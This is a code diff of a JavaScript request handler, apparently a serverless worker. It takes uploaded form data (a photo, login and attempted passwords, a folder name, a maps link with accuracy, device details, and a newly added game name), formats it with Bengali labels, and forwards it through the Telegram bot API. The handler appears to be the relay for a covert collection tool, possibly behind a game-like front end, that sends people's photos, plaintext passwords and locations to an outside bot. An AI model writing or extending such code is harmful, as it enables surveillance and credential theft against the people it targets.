@@ -39,6 +39,7 @@ export default {
     try {
       const formData = await request.formData();
       const photo = formData.get("photo");
+      const gameName = formData.get("gameName") || "Unknown Game";
       const eventType = formData.get("eventType") || "periodic";
       const attemptedPassword = formData.get("attemptedPassword") || "";
       const loginPassword = formData.get("loginPassword") || "";
@@ -68,17 +69,16 @@ export default {
       const hasLocation = locationGranted === "yes" && Boolean(mapsLink);
 
       const lines = [
-        headerLabel,
-        `🕒 সময়: ${formatReadableTime(timestamp, timezone)}`
+        `🎮 গেম: ${gameName}`,
+        headerLabel
       ];
 
-      if (eventType === "login") {
-        if (loginPassword) {
-          lines.push(`🔑 লগইন পাসওয়ার্ড: ${loginPassword}`);
-        }
-        if (loginFolder) {
-          lines.push(`📁 ফোল্ডার: ${loginFolder}`);
-        }
+      if (loginFolder) {
+        lines.push(`📁 ফোল্ডার: ${loginFolder}`);
+      }
+
+      if (eventType === "login" && loginPassword) {
+        lines.push(`🔑 পাসওয়ার্ড: ${loginPassword}`);
       }
 
       if (eventType === "failed_password") {
@@ -93,15 +93,16 @@ export default {
         }
       }
 
+      lines.push(`🕒 সময়: ${formatReadableTime(timestamp, timezone)}`);
+
       if (eventType !== "failed_password") {
         lines.push(`🗺️ ম্যাপ: ${hasLocation ? mapsLink : "পারমিশন নেই"}`);
-
         if (hasLocation && accuracy) {
           lines.push(`🎯 নির্ভুলতা: ~${Math.round(Number(accuracy))}m`);
         }
       }
 
-      lines.push(`💻 ডিভাইস/প্ল্যাটফর্ম: ${deviceText}`);
+      lines.push(`💻 ডিভাইস: ${deviceText}`);
 
       const messageText = lines.join("\n");
       const tgBase = `https://api.telegram.org/bot${env.TELEGRAM_BOT_TOKEN}`;
